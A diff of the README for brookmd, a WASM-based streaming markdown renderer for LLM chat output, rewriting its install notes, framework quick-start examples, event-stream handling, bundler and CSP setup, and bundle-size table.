@@ -1,291 +1,484 @@
 # brookmd
 
-Zero-dep streaming markdown for the browser. Rust→WASM core, one Web Worker per stream, incremental parse with speculative closure for mid-stream constructs.
+Renders markdown while it is still being written, for chat and other LLM output. A
+Rust parser compiled to WASM runs in a Web Worker, parses only the end of the text as
+tokens arrive, and leaves finished blocks alone. It has no runtime dependencies.
 
-Drop in a streaming-aware renderer — **React, Vue, Svelte, Solid, a framework-agnostic `<brook-markdown>` Web Component, or the vanilla DOM mount** — wire each LLM stream to a `BrookClient`, and the markdown renders incrementally off the main thread, block by block, with stable identities so unchanged blocks never re-reconcile.
-
-Parsing runs entirely **off the main thread** — each stream gets its own pooled Web Worker, so many concurrent LLM responses render without contending for the UI thread. On each token the parser re-parses only the **active tail**, not the whole document; patches cross the worker boundary as **verified splices** (not full re-sends, so emitted bytes stay O(n) even for one giant growing block); and heavy renderers (math, mermaid) are **deferred until a block closes** — code fences highlight as they stream, re-tokenizing only the last line rather than the whole block per chunk. The result is low retained memory and a main thread that stays responsive while streaming. See [the live demo](https://md.hsingh.app/).
-
-> **Beyond the browser:** the same Rust core also powers experimental React
-> Native, Swift (iOS/macOS), Kotlin/Android, Flutter, and C-ABI bindings —
-> every platform speaks the same versioned wire, byte-for-byte. See the
-> [platform matrix](https://github.com/siinghd/brookmd#platforms) in the
-> repository README.
+There are renderers for React, Vue, Svelte, Solid, a `<brook-markdown>` element and
+the plain DOM, and a server renderer that needs no worker. [Live demo](https://md.hsingh.app/).
 
 ## Install
 
 ```bash
-bun add brookmd     # or: npm i brookmd / pnpm add brookmd
+npm i brookmd
 ```
 
-brookmd ships **compiled, non-minified ESM** (`dist/*.js` + `.d.ts` types) plus
-the compiled WASM — no raw `.ts`/`.tsx` source. The worker and WASM asset are
-referenced with the **web-standard `new URL(asset,
-import.meta.url)`** pattern, so any bundler with asset-module support resolves
-them: **Vite** (the reference setup), **webpack 5**, **Rollup** (with asset
-modules), **Parcel**, and **Next.js** (App Router — Turbopack *and* webpack;
-**verified on Next.js 16**, see the [Next.js callout](#nextjs) below).
-
-The streaming client (`<BrookMarkdown>` / `BrookClient`) is **browser-only** (it
-constructs Web Workers). For **server-side / static rendering of finished
-content** — SSR, React Server Components, build steps — use the worker-free,
-synchronous [`brookmd/server`](#server-side-rendering) entry. The framework packages — `react`,
-`vue`, `svelte`, `solid-js` — are all **optional** peer dependencies; you only
-need the one whose binding you import. The framework-free entries
-(`brookmd/client`, `brookmd/dom`, `brookmd/element`, and `brookmd/server`) need
-none. (The bare `brookmd` entry re-exports the React component surface, so it
-pulls `react` — import from `brookmd/client` if you want a framework-free core.)
-
-> **Vite — one-line config.** Vite's dependency pre-bundling (esbuild) hoists
-> the wasm-bindgen glue into `.vite/deps/`, which breaks the relative
-> `new URL("…_bg.wasm", import.meta.url)` lookup so the worker file can't start.
-> brookmd then falls back to a copy embedded in the package, an extra download.
-> Exclude brookmd from pre-bundling to avoid it:
->
-> ```ts
-> // vite.config.ts
-> export default defineConfig({
->   optimizeDeps: { exclude: ["brookmd"] },
-> });
-> ```
->
-> No other bundler needs this — it's specific to Vite's optimizer.
-
-<a id="nextjs"></a>
-
-> **Next.js (App Router) — one requirement.** Works on **Next.js** with
-> **Turbopack** (the default for both `next dev` and `next build`) or webpack.
-> Since 0.17.0 brookmd ships **compiled ESM**, so **no `transpilePackages` or
-> other build config is needed** — earlier versions required it only because the
-> package shipped raw TypeScript, which Next does not compile inside
-> `node_modules`. That no longer applies.
->
-> **Use it from a Client Component.** `<BrookMarkdown>` uses React hooks (and
-> spawns a Web Worker on mount), so it must carry `"use client"` — it can't be
-> a Server Component. (It is still SSR-safe: on the server it renders an empty
-> shell and only starts streaming after hydration, so there's no SSR crash —
-> the constraint is hooks, not the worker.)
->
-> ```tsx
-> "use client";
-> import { BrookMarkdown } from "brookmd/react";
->
-> export default function Answer({ stream }: { stream: AsyncIterable<string> }) {
->   return <BrookMarkdown stream={stream} />;
-> }
-> ```
->
-> **Create the `stream` in Client Component code, not in a Server Component.**
-> A `Response` / `ReadableStream` / `AsyncIterable` isn't serializable, so it
-> can't be passed as a prop from a Server Component (e.g. `page.tsx`) — that
-> throws *"Only plain objects can be passed to Client Components."* Pass a
-> serializable prop (a URL, the chat messages) from the server and open the
-> stream on the client — e.g. `stream={await fetch("/api/chat")}` from a client
-> effect, or the `useBrookStream` hook (see [Quick start](#quick-start)).
->
-> That's it — Turbopack bundles the worker and emits the `.wasm` to
-> `_next/static/media` itself, so no extra asset/loader config is needed (and the
-> Vite `optimizeDeps` workaround above does **not** apply). Both `next dev` and
-> `next build && next start` are verified to spawn the worker, load the WASM, and
-> stream markdown. _Dev tip:_ open the app on `localhost` — Next dev blocks
-> cross-origin dev resources (HMR, chunks) from other hosts (e.g. `127.0.0.1`)
-> unless you add them to `allowedDevOrigins` in `next.config`.
+`react`, `vue`, `svelte` and `solid-js` are optional peer dependencies: you need only
+the one you use.
 
 ## Quick start
 
+### React
+
+`POST /api/chat` stands for your endpoint. It can send plain text or the event stream
+of an LLM API:
+
+<!-- typechecked -->
+```tsx
+import { useState } from "react";
+import { createRoot } from "react-dom/client";
+import { BrookMarkdown, chatDefaults } from "brookmd/react";
+import "brookmd/styles.css";
+
+function Chat() {
+  const [answer, setAnswer] = useState<Response | null>(null);
+  const ask = async () => setAnswer(await fetch("/api/chat", { method: "POST" }));
+
+  return (
+    <main>
+      <button onClick={ask}>Ask</button>
+      <BrookMarkdown stream={answer} config={chatDefaults} />
+    </main>
+  );
+}
+
+createRoot(document.getElementById("root")!).render(<Chat />);
+```
+
+If your app already keeps the message as a string that grows, pass that instead:
+
+<!-- typechecked -->
+```tsx
+import { BrookMarkdown, chatDefaults } from "brookmd/react";
+
+export function Message({ text, isStreaming }: { text: string; isStreaming: boolean }) {
+  return <BrookMarkdown content={text} streaming={isStreaming} config={chatDefaults} />;
+}
+```
+
+Pass `streaming={false}` when the message is complete. brookmd does not guess it, and
+until then the last block stays open: a finished code block has no Copy button.
+
+`brookmd/styles.css` is optional. Without it the output is unstyled HTML, and code has
+no colours. See [Styling](#styling).
+
+### Plain HTML, no build step
+
+`brookmd/standalone` is one file with the parser inside. Loading it registers
+`<brook-markdown>`. It is new in the release after 0.30.2, so these URLs work once
+that release is on npm:
+
+```html
+<!doctype html>
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/brookmd/dist/styles.css">
+<script type="module" src="https://cdn.jsdelivr.net/npm/brookmd/dist/standalone.js"></script>
+
+<brook-markdown># Hello **world**</brook-markdown>
+```
+
+Pin a version in production (`brookmd@x.y.z`). To feed the element text as it
+arrives, call its `append(text)` and `finalize()`.
+
+### Vue
+
+```vue
+<script setup lang="ts">
+import { BrookMarkdown } from "brookmd/vue";
+import { chatDefaults } from "brookmd/client";
+import "brookmd/styles.css";
+
+defineProps<{ text: string; streaming: boolean }>();
+</script>
+
+<template>
+  <BrookMarkdown :content="text" :streaming="streaming" :config="chatDefaults" />
+</template>
+```
+
+### Svelte
+
+```svelte
+<script lang="ts">
+  import { brookMarkdownString } from "brookmd/svelte";
+  import { chatDefaults } from "brookmd/client";
+  import "brookmd/styles.css";
+
+  export let text: string;
+  export let streaming: boolean;
+</script>
+
+<div use:brookMarkdownString={{ content: text, streaming, config: chatDefaults }}></div>
+```
+
+Svelte 5 accepts this too. In a component that uses runes, take the props with
+`let { text, streaming } = $props()`.
+
+### Solid
+
+```tsx
+import { BrookMarkdown } from "brookmd/solid";
+import { chatDefaults } from "brookmd/client";
+import "brookmd/styles.css";
+
+export function Message(props: { text: string; streaming: boolean }) {
+  return <BrookMarkdown content={props.text} streaming={props.streaming} config={chatDefaults} />;
+}
+```
+
+### Complete apps
+
+[`examples/`](https://github.com/siinghd/brookmd/tree/main/examples) has a React chat
+on Vite with Tailwind and dark mode, a Next.js App Router app with server-rendered
+history, and a single HTML file. None needs an API key.
+
+React Native has its own package,
+[`brookmd-react-native`](https://www.npmjs.com/package/brookmd-react-native), and there
+are experimental Swift, Kotlin, Flutter and C bindings: see the
+[platform table](https://github.com/siinghd/brookmd#platforms).
+
+## What each framework gets
+
+| | React | Vue 3 | Svelte 4, 5 | Solid | `<brook-markdown>` | DOM |
+|---|---|---|---|---|---|---|
+| Import from | `brookmd/react` | `brookmd/vue` | `brookmd/svelte` | `brookmd/solid` | `brookmd/element` | `brookmd/dom` |
+| A client you drive | `<BrookMarkdown client>` | `<BrookMarkdown :client>` | `use:brookMarkdown` | `<BrookMarkdown client>` | `.client` | `mountBrookMarkdown` |
+| A growing string | `content`, or `useBrookMarkdownString` | `:content`, or `useBrookMarkdownString` | `use:brookMarkdownString` | `content`, or `createBrookMarkdownString` | `client.setContent` | `client.setContent` |
+| A response or stream | `stream`, or `useBrookStream` | `client.pipeFrom` | `client.pipeFrom` | `client.pipeFrom` | `src` for plain markdown, or `client.pipeFrom` | `client.pipeFrom` |
+| Replace a whole block | component | function returning a node or string | same | same | same | same |
+| Replace one HTML tag | `components.a`, … | no | no | no | no | no |
+| `urlTransform`, `sanitize`, `decorators`, `onLinkClick`, `virtualize`, `stickToBottom` | yes | yes | yes | yes | yes | yes |
+| Placeholder until the first block | `fallback` | no | no | no | no | no |
+| Even pacing | `useSmoothText` | `smoothText` | `smoothText` | `smoothText` | `smoothText` | `smoothText` |
+| Math, diagrams, table buttons | `<Enhance>` | `enhance` | `enhance` | `enhance` | `enhance` | `enhance` |
+| Id of the block still streaming | `client.getSnapshot()` | `useTailBlockId` | `tailBlockId` | `createTailBlockId` | `client.getSnapshot()` | `handle.openBlockId()` |
+
+`smoothText` is in [`brookmd/stream`](#even-pacing), and `enhance` in
+[`brookmd/enhance`](#math-diagrams-and-table-buttons--brookmdenhance). `enhance` works on
+the DOM that every renderer produces, but only React and `mountBrookMarkdown` output has
+been tested with it.
+
+## Moving from a component that takes a string
+
+If you render markdown with a component that gets the whole text as its child, most
+things have a direct counterpart:
+
+| You have | Here |
+|---|---|
+| the markdown as `children` | the same, plus `streaming`: `<BrookMarkdown streaming={isStreaming}>{text}</BrookMarkdown>` |
+| a map from tag to component | [`components`](#custom-components--overrides). A tag override gets the element's attributes and `children`; there is no syntax-tree `node` prop |
+| an extension for tables, strikethrough, task lists, bare links | built in and on |
+| an extension for math | `gfmMath` (on in `chatDefaults`) and [`katexEnhancer`](#math-diagrams-and-table-buttons--brookmdenhance) |
+| an extension for footnotes, or line breaks | `gfmFootnotes`, `softBreaks` |
+| a plugin that rewrites text | [`decorators`](#inline-text-decorators) |
+| a plugin that adds syntax or edits the tree | no equivalent. [Component tags](#component-tags) cover custom elements the model writes |
+| a syntax highlighter | built in; [bring your own](#bring-your-own-highlighter) with `components.CodeBlock` |
+| raw HTML passed through | escaped unless you ask: [`htmlAllowlist`](#safe-raw-html) for a safe subset |
+| a URL rewriting function | [`urlTransform`](#inline-text-decorators), or [`createUrlPolicy`](#images-and-links-can-leak-data--createurlpolicy) to restrict origins |
+
+Three differences to expect:
+
+- **Rendering is not synchronous.** The live component fills in after the worker
+  answers, so a test has to wait for the text, and server HTML needs
+  [`brookmd/server`](#server-side-rendering) or `fallback`.
+- **There is a wrapper.** Blocks sit in `<div class="brook-md">`, each in a `<div>` of
+  its own.
+- **Keep object and function props outside the component.** A new `components` or
+  `urlTransform` on every render makes every block render again.
+
+## Chat in React
+
+### What `chatDefaults` turns on
+
+The library's own defaults are strict CommonMark. Models write something looser, so
+`chatDefaults` is a `ParserConfig` with these set:
+
+| Option | Effect |
+|---|---|
+| `softBreaks` | a single newline is a visible line break |
+| `cjkFriendly` | `**注意：**请` is bold, and a URL ends at `。` |
+| `dirAuto` | each block picks its own text direction, for Arabic beside English |
+| `a11y` | labelled task checkboxes, `scope` on table headers |
+| `blockData` | typed data for overrides: `props.table`, `props.heading`, … |
+| `gfmMath` | `$…$` and `$$…$$` become markup for a typesetter you add |
+| `htmlAllowlist: ["br", "sub", "sup"]`, `blockHtml` | those three tags work, also alone on a line; all others are escaped |
+
+It is a frozen object. Extend it with a spread, outside the component:
+
 ```ts
-import { BrookClient, BrookMarkdown } from "brookmd";
-
-// One client per stream. Spawns a Web Worker that owns a Rust parser.
-const client = new BrookClient();
-
-// Feed chunks as they arrive from your SSE / fetch reader.
-for await (const delta of streamFromAi()) {
-  client.append(delta);
-}
-client.finalize();
+const config = { ...chatDefaults, componentTags: ["think"] };
 ```
 
-In React — pass the stream straight to `<BrookMarkdown>`. It owns the client,
-pipes the stream, supersedes it if it changes, and cleans up on unmount:
+It is exported from `brookmd`, `/react`, `/client` and `/server`. In a Server Component
+import it from `brookmd/server`: exports of `brookmd/react` are client references there.
+
+The config is read once, when the component mounts. With footnotes on, give each
+message its own prefix, or the links of every message jump to the first one:
 
 ```tsx
-import { BrookMarkdown } from "brookmd/react";
-
-export function ChatMessage({ stream }: { stream: AsyncIterable<string> }) {
-  return <BrookMarkdown stream={stream} />;
-}
+const [config] = useState(() => ({ ...chatDefaults, gfmFootnotes: true, footnoteIdPrefix: message.id }));
 ```
 
-`stream` accepts an `AsyncIterable<string>` (e.g. SSE deltas), a `Response`, or
-a `ReadableStream<Uint8Array>` — so `<BrookMarkdown stream={await fetch("/api/chat")} />`
-works too.
+### `useChat` from the AI SDK
 
-Need the client handle (for `outline()` / `getMetrics()` / a shared client)? Use
-the `useBrookStream` hook — same lifecycle, returns the owned client:
+`useChat` holds each message as `parts`. Join the text parts and pass the string:
 
-```tsx
-import { BrookMarkdown, useBrookStream } from "brookmd/react";
-
-export function ChatMessage({ stream }: { stream: AsyncIterable<string> }) {
-  const client = useBrookStream(stream);
-  return <BrookMarkdown client={client} />;
-}
-```
-
-### Chat UI defaults
-
-Five flags an LLM chat UI almost always wants — each off by default because the
-library's default is strict CommonMark, not because it is the better choice here:
-
-```tsx
-import { getDefaultPool } from "brookmd";
-import { BrookMarkdown, useBrookStream } from "brookmd/react";
-import { useEffect } from "react";
-
-// Hoist the config and the overrides — a fresh object each render busts the
-// per-block memo, so every block re-renders on every patch.
-const chatConfig = {
-  softBreaks: true, // a lone \n renders as <br> — models write chat prose, not CommonMark
-  dirAuto: true,    // per-block dir="auto", so an Arabic answer renders RTL beside an English one
-  a11y: true,       // task-list <label>s + <th scope="col">
-  blockData: true,  // typed props.table / heading / code — toolbars from data, not HTML re-parsing
-  gfmMath: true,    // $…$ / $$…$$ / \(…\) / \[…\] (only if your model emits LaTeX)
-};
-
-export function Answer({ stream }: { stream: AsyncIterable<string> }) {
-  // Hide the one-time WASM init behind the user's typing, not the first token.
-  useEffect(() => { getDefaultPool().warm(); }, []);
-  const client = useBrookStream(stream, { config: chatConfig });
-  return <BrookMarkdown client={client} className="brook-caret" stickToBottom />;
-}
-```
-
-`className="brook-caret"` opts into the theme's [streaming
-caret](#streaming-caret); drop it if you draw your own.
-
-### Already holding a growing string? — `useBrookMarkdownString`
-
-Many apps keep the streaming message as a **single growing string prop** (it
-re-renders with the full text-so-far each token), not as a stream. Feed that
-string straight in — `useBrookMarkdownString` diffs it for you and forwards only
-the delta, so you don't hand-roll an append/reset bridge:
-
-```tsx
-import { BrookMarkdown, useBrookMarkdownString } from "brookmd/react";
-
-export function ChatMessage({ text, streaming }: { text: string; streaming: boolean }) {
-  const client = useBrookMarkdownString(text, { streaming });
-  return <BrookMarkdown client={client} />;
-}
-```
-
-It handles the two shapes a controlled string takes: a **prefix-extension** (the
-common token-by-token growth) appends only the new suffix; a **divergence** (e.g.
-the finished text swapped for a re-processed final string — bolded numbers,
-wrapped tickers) resets and reparses. Pass `streaming: false` once the content is
-final so the last block commits (a finished code fence then highlights). The
-framework-neutral primitive is **`client.setContent(fullString, { done })`** —
-use it from any binding.
-
-> **Transforming streamed content?** If the enrichment runs **live per token**
-> (e.g. bold every number as it arrives), do it at **render time** via
-> [`components`](#custom-components--overrides) — keep the markdown source
-> append-only so parsing stays incremental. Re-transforming the *whole* string
-> each token (so earlier bytes change) forces `setContent` to reparse every tick
-> (O(n²)); that's what render-time overrides avoid. `setContent`'s reset path is
-> for the **once**-at-the-end reprocess swap, not per-token rewrites. That swap
-> is seamless: the current view stays on screen while the new string reparses —
-> the document never blanks, scroll never moves, and blocks whose rendered
-> content is unchanged keep their identity (and React keys), so only genuinely
-> changed blocks re-render. (`setContent("")` is an explicit clear and resets
-> immediately.)
-
-### With the Vercel AI SDK (`useChat`)
-
-`useChat` hands you each message as `parts`, and the assistant's text part grows
-token by token — exactly the controlled-string shape above. Join the text parts
-and pass the result straight in:
-
+<!-- typechecked -->
 ```tsx
 import { useChat } from "@ai-sdk/react";
-import { BrookMarkdown, useBrookMarkdownString } from "brookmd/react";
+import { BrookMarkdown, chatDefaults } from "brookmd/react";
 
-// Hoisted — see the memoization note in `components`.
-const components = { a: (p: any) => <a {...p} /> };
+type Message = { id: string; parts: { type: string; text?: string }[] };
 
 export function Thread() {
-  const { messages, status } = useChat();
-  // `status` describes the LAST message only — earlier ones are finished.
-  return messages.map((m, i) => (
-    <Answer key={m.id} message={m} streaming={status === "streaming" && i === messages.length - 1} />
-  ));
-}
+  const { messages, status } = useChat() as { messages: Message[]; status: string };
 
-function Answer(props: {
-  message: { parts: Array<{ type: string; text?: string }> };
-  streaming: boolean;
-}) {
-  const text = props.message.parts.map((p) => (p.type === "text" ? p.text ?? "" : "")).join("");
-  const client = useBrookMarkdownString(text, { streaming: props.streaming });
-  return <BrookMarkdown client={client} components={components} />;
+  return messages.map((m, i) => (
+    <BrookMarkdown
+      key={m.id}
+      content={m.parts.map((p) => (p.type === "text" ? p.text : "")).join("")}
+      // `status` is about the last message only. Earlier ones are finished.
+      streaming={status === "streaming" && i === messages.length - 1}
+      config={chatDefaults}
+    />
+  ));
 }
 ```
 
-> **Pass `streaming: false` when the message finishes — it is not inferred.**
-> Omit it (or leave it `true`) and the stream stays OPEN forever: the last block
-> never commits, so a finished code fence never highlights and never shows its
-> copy button, and a streaming caret never stops blinking. brookmd deliberately
-> refuses to infer "done" from an unchanged string — a caller who grows the text
-> without the flag would re-finalize on every token, an O(n²) reparse trap.
+### LLM event streams
 
-One client per message, so re-rendering the thread never re-parses history, and
-`getDefaultPool().warm()` in the chat shell (see [Chat UI
-defaults](#chat-ui-defaults)) keeps WASM init off the first answer.
+When `stream` (or `client.pipeFrom`) gets a `Response` whose type is
+`text/event-stream`, brookmd reads the text out of it. It recognises the OpenAI (Chat
+Completions and Responses), Anthropic, Gemini (`alt=sse`) and AI SDK formats, and
+servers compatible with them. Reasoning and tool calls are skipped.
 
-<details>
-<summary>Full manual control (caller-owned client)</summary>
+To keep the text yourself, or to read another format, use `textDeltas`:
 
-When you want to drive the stream yourself, pass a `client` you own — the
-component never destroys it:
+<!-- typechecked -->
+```ts
+import { textDeltas } from "brookmd/stream";
+
+export async function readAnswer(prompt: string, onText: (text: string) => void, signal: AbortSignal) {
+  const response = await fetch("/api/chat", { method: "POST", body: JSON.stringify({ prompt }), signal });
+  let text = "";
+  for await (const delta of textDeltas(response, { signal })) onText((text += delta));
+}
+```
+
+- `format` is `"auto"` (the default), `"openai"`, `"anthropic"`, `"gemini"`,
+  `"ai-sdk"`, or a function `(event: { event?, data, json? }) => string | null | undefined`
+  that returns the text of one event. The function sees error events too: throw to
+  report one.
+- An error event, a status that is not `ok`, or a stream it cannot find text in throws
+  a `StreamError` (an `Error` with `status?` and `type?`). In React it reaches `onError`.
+- Text that resumes after a tool call or reasoning starts after a blank line, so that its
+  markdown is a block of its own. A `format` function gets no such separators.
+- `textDeltas(response)` can be written inline in JSX: the same response gives the same
+  iterable. A response can be read once; use `response.clone()` for a second reader.
+
+### Even pacing
+
+Tokens arrive in bursts. `useSmoothText` shows a growing string at an even pace:
+
+<!-- typechecked -->
+```tsx
+import { BrookMarkdown, chatDefaults } from "brookmd/react";
+import { useSmoothText } from "brookmd/stream/react";
+
+export function Message({ text, streaming }: { text: string; streaming: boolean }) {
+  return <BrookMarkdown {...useSmoothText(text, { streaming })} config={chatDefaults} />;
+}
+```
+
+Text that is there on the first render shows at once. The options are `maxLagMs` (the
+longest any text is held back, default 400), `charsPerSecond` (a minimum pace) and
+`unit` (`"word"` or `"grapheme"`). Pacing is off in a hidden tab and under
+`prefers-reduced-motion`.
+
+In other frameworks use `smoothText` from `brookmd/stream`, and for an async iterable
+`smoothStream(deltas)`:
+
+```ts
+const smooth = smoothText((text, done) => client.setContent(text, { done }));
+smooth.update(fullText);                 // on every change
+smooth.update(fullText, { done: true }); // at the end
+smooth.dispose();                        // on teardown
+```
+
+### Server-rendered history — `fallback`
+
+`fallback` is shown until the first block arrives, on the server too. Give it the static
+renderer and saved messages are in the page's HTML before any script runs:
 
 ```tsx
-import { useEffect, useState } from "react";
-import { BrookClient, BrookMarkdown } from "brookmd";
+// page.tsx, a Server Component
+import { chatDefaults, initBrook } from "brookmd/server";
+import { BrookMarkdownStatic } from "brookmd/server/react";
+import { Answer } from "./answer"; // "use client", renders <BrookMarkdown fallback={fallback} …>
 
-export function ChatMessage({ stream }: { stream: AsyncIterable<string> }) {
-  const [client] = useState(() => new BrookClient());
-  useEffect(() => () => client.destroy(), [client]);
-  useEffect(() => {
-    const ac = new AbortController();
-    client.pipeFrom(stream, { signal: ac.signal }); // pipeFrom also accepts AsyncIterable
-    return () => ac.abort();
-  }, [client, stream]);
+export default async function Page() {
+  await initBrook();
+  const text = await loadMessage();
+  return <Answer text={text} fallback={<BrookMarkdownStatic content={text} config={chatDefaults} />} />;
+}
+```
+
+[`examples/next-app-router`](https://github.com/siinghd/brookmd/tree/main/examples/next-app-router)
+is the whole app. Do not use `fallback` as a loading spinner: an answer that turns out
+empty keeps it forever.
+
+### More control
+
+`useBrookStream(stream, { config, onError })` and
+`useBrookMarkdownString(text, { streaming, config, onError })` do the same as the
+`stream` and `content` props and return the `BrookClient`, for `outline()`,
+`getMetrics()` and the rest. Pass it as `client`:
+
+<!-- typechecked -->
+```tsx
+import { BrookMarkdown, chatDefaults, useBrookStream } from "brookmd/react";
+
+export function Answer({ stream }: { stream: AsyncIterable<string> }) {
+  const client = useBrookStream(stream, { config: chatDefaults });
   return <BrookMarkdown client={client} />;
 }
 ```
+
+- **`stream` needs a stable identity.** A new one replaces the old document. Keep it in
+  state; do not create a generator in JSX.
+- **`null` stops reading and keeps the text.** Keep to one mode per message: going from
+  `stream` to `content` starts over.
+- **StrictMode is fine.** A single-use stream is read once, although React mounts the
+  component twice in development.
+- **A string that changes in the middle** (not only at its end) is parsed again from the
+  start. That is right for one final correction. To change text on every token, such as
+  making numbers bold, use [`decorators`](#inline-text-decorators) or
+  [`components`](#custom-components--overrides) instead.
+- **Load the parser early.** `getDefaultPool().warm()` in an effect of your chat shell
+  starts the worker before the first token needs it.
+
+Framework-neutral code can call `client.setContent(fullText, { done })`, which is what all
+the string helpers use. A replacement keeps the old view on screen until the new one is
+ready, and unchanged blocks keep their identity. `setContent("")` clears at once.
+
+## Bundlers and hosting
+
+The worker and the WASM are separate files, referenced with the standard
+`new URL(file, import.meta.url)`. Vite, webpack 5, Rollup, Parcel and Next.js understand
+it without configuration. Where the worker file cannot start (another origin, a CDN that
+moved it, some dev servers), brookmd starts a copy embedded in the package, which is an
+extra download of about 135 kB. With no `Worker` at all, as in component tests, it parses
+on the current thread.
+
+<details>
+<summary>Vite: one line that saves a download in development (Vite 5 to 7)</summary>
+
+`vite dev` pre-bundles dependencies, which moves brookmd's worker away from its WASM
+file. The embedded copy takes over, with a warning in the console. To avoid that:
+
+```ts
+// vite.config.ts
+export default defineConfig({
+  optimizeDeps: { exclude: ["brookmd"] },
+});
+```
+
+Checked with 5.4, 6.4, 7.3 and 8.4: all render without it, Vite 8 does not need the
+fallback, and production builds never did.
 
 </details>
 
-> **StrictMode note:** a stream (SSE generator / `Response`) can be consumed only
-> once. `<BrookMarkdown stream>` and `useBrookStream` keep the running pipe across
-> React StrictMode's dev-only double-mount, so it renders whole. The hand-written
-> effects above abort and re-pipe, so there it may be truncated in development.
+<a id="nextjs"></a>
 
-Multiple concurrent streams just need multiple clients — each runs in its own worker, so they don't share main-thread budget.
+<details>
+<summary>Next.js</summary>
+
+No configuration: no `transpilePackages`, no loader. `next build`, `next start` and
+`next dev` are checked on Next.js 16 with Turbopack.
+
+- `<BrookMarkdown>` uses hooks, so the file that passes it functions or a stream needs
+  `"use client"`. It renders an empty root on the server, or its `fallback`.
+- Open the stream in client code. A `Response` cannot be a prop of a Client Component
+  that a Server Component renders. Pass text or a URL.
+- `brookmd/styles.css` is global CSS. The App Router can import it anywhere; the Pages
+  Router only from `pages/_app`.
+- In development open the app on `localhost`. Next blocks development files requested
+  from other hosts, unless you list them in `allowedDevOrigins`.
+
+</details>
+
+<details>
+<summary>Content-Security-Policy</summary>
+
+Checked in Chromium:
+
+| Setup | `script-src` | `worker-src` |
+|---|---|---|
+| Bundled, same origin | `'self' 'wasm-unsafe-eval'` | `'self'` |
+| `brookmd/standalone`, or files from another origin | also that origin | `blob:` |
+| No worker allowed | `'self' 'wasm-unsafe-eval'` | `'none'`, with the in-process pool |
+
+`'unsafe-eval'` is never needed. The in-process pool parses on the page's own thread:
+
+```ts
+import { createInProcessPool } from "brookmd/in-process";
+
+const pool = createInProcessPool(); // share one between clients
+const client = new BrookClient({ pool });
+```
+
+Add `img-src` too: see [Images and links can leak data](#images-and-links-can-leak-data--createurlpolicy).
+
+</details>
+
+### Size
+
+What each import adds, minified, without the framework. An app downloads its entry, the
+worker file and the WASM; the `brookmd/server` figures leave out the WASM. Produced by
+`scripts/size.mjs`, and CI fails when an entry grows past its budget.
+
+<!-- sizes:start (scripts/size.mjs --write) -->
+| | gzip | brotli |
+|---|---|---|
+| `brookmd` | 25.3 kB | 22.6 kB |
+| `brookmd/client` | 7.8 kB | 7.0 kB |
+| `brookmd/react` | 24.8 kB | 22.2 kB |
+| `brookmd/stream` | 4.1 kB | 3.8 kB |
+| `brookmd/stream/react` | 1.4 kB | 1.3 kB |
+| `brookmd/server` | 4.1 kB | 3.7 kB |
+| `brookmd/server/react` | 11.0 kB | 9.8 kB |
+| `brookmd/dom` | 16.5 kB | 14.8 kB |
+| `brookmd/element` | 24.0 kB | 21.5 kB |
+| `brookmd/vue` | 23.3 kB | 20.9 kB |
+| `brookmd/svelte` | 22.7 kB | 20.5 kB |
+| `brookmd/solid` | 23.2 kB | 20.8 kB |
+| `brookmd/standalone` | 164.2 kB | 139.4 kB |
+| `brookmd/in-process` | 5.4 kB | 4.9 kB |
+| `brookmd/highlight` | 4.8 kB | 4.2 kB |
+| `brookmd/html-to-react` | 3.9 kB | 3.5 kB |
+| `brookmd/block-props` | 0.8 kB | 0.7 kB |
+| `brookmd/worker-core` | 1.1 kB | 0.9 kB |
+| `brookmd/enhance` | 5.4 kB | 4.9 kB |
+| `brookmd/enhance/react` | 1.7 kB | 1.5 kB |
+| `brookmd/styles.css` | 7.5 kB | 6.4 kB |
+| worker file | 3.6 kB | 3.3 kB |
+| WASM parser | 100.4 kB | 84.7 kB |
+| event-stream decoder, on demand | 2.7 kB | 2.5 kB |
+| embedded copy, only if the worker file cannot start | 134.3 kB | 113.3 kB |
+<!-- sizes:end -->
 
 ## Framework bindings
 
-`BrookClient` is framework-neutral — it owns the worker and exposes
-`subscribe`/`getSnapshot`. Pick a renderer to put its blocks on screen. Every
-binding below is thin glue over the same incremental DOM renderer, so they
-share one identity contract: a committed block's node is never recreated, only
-the streaming tail re-renders.
+The [quick start](#quick-start) shows the short form for each framework. This section
+is about driving a `BrookClient` yourself: it owns the worker and exposes
+`subscribe` / `getSnapshot`, and a renderer puts its blocks on screen. The bindings
+below are thin glue over one incremental DOM renderer: a committed block's node is
+never recreated, only the streaming tail re-renders.
 
 **One ownership rule across all bindings:** the renderer's teardown (React
 unmount, `handle.destroy()`, element disconnect, etc.) frees only the rendered
-DOM and the subscription — it **never** destroys the client. You call
-`client.destroy()` when you're done with the stream. (React's `<BrookMarkdown>`,
+DOM and the subscription — it **never** destroys a client you passed in. You call
+`client.destroy()` when you're done with the stream. A client the binding made itself,
+for a `content` string, goes with it. (React's `<BrookMarkdown>`,
 documented [below](#brookmarkdown-react), is the same.)
 
 ### Vanilla / any framework — `brookmd/dom`
@@ -299,16 +492,9 @@ const handle = mountBrookMarkdown(client, document.getElementById("out")!, {
   stickToBottom: true,
 });
 
-// Feed it from a fetch/SSE reader:
-const reader = (await fetch("/api/chat")).body!.getReader();
-const dec = new TextDecoder();
-for (;;) {
-  const { value, done } = await reader.read();
-  if (done) break;
-  client.append(dec.decode(value, { stream: true })); // stream:true carries multibyte across chunks
-}
-client.append(dec.decode());
-client.finalize();
+// Text, an LLM event stream, a ReadableStream or an async iterable of strings:
+await client.pipeFrom(await fetch("/api/chat"));
+// …or by hand: client.append(delta) as text arrives, then client.finalize().
 
 // Teardown: destroy BOTH — the renderer and the client you created.
 handle.destroy();
@@ -316,8 +502,8 @@ client.destroy();
 ```
 
 **Already holding a growing string?** There's no framework reactivity to wrap,
-so just call **`client.setContent(fullString, { done })`** instead of the
-`append` loop — it diffs internally (prefix → delta; divergence → reparse) and
+so just call **`client.setContent(fullString, { done })`** instead of
+`pipeFrom` — it diffs internally (prefix → delta; divergence → reparse) and
 finalizes on `done`. That's the same primitive the React/Vue/Svelte/Solid
 controlled-string helpers wrap; in vanilla you call it directly.
 
@@ -366,6 +552,7 @@ defineBrookMarkdown(); // defines <brook-markdown>; pass a custom tag name if yo
 // or caller-owned streaming — drive your own client:
 const el = document.querySelector("brook-markdown");
 el.client = myBrookClient;             // element subscribes; never destroys it
+el.urlTransform = createUrlPolicy();   // functions and objects are properties
 el.components = { Thinking: (p) => myNode(p) };
 myBrookClient.append(delta);
 ```
@@ -384,7 +571,8 @@ alone.
 |---|---|
 | content | `markdown`, `src` |
